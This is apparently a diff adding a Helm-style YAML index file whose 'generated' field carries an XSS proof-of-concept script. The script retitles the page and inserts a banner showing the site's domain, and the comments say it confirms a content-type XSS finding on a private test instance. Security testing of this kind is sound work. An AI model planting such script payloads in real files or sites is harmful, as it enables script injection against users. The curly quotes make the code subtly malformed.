@@ -1,0 +1,7 @@
+apiVersion: v1
+entries: {}
+Benign security-test marker only. Changes the page title and shows a visible
+banner — no data exfiltration, no redirects, no third-party interaction.
+This file exists solely to confirm a content-type-inference XSS finding
+against a local, private test instance of platform-provisioner-ui.
+generated: "<script>document.title=‘XSS-POC-FIRED: ’ + document.domain; document.body.insertAdjacentHTML(‘afterbegin’,‘<div style=“background:#ffe28a;color:#000;padding:12px;font:16px monospace;border:3px solid #d00">XSS PROOF-OF-CONCEPT FIRED on origin: ’ + document.domain + ‘</div>’);</script>"
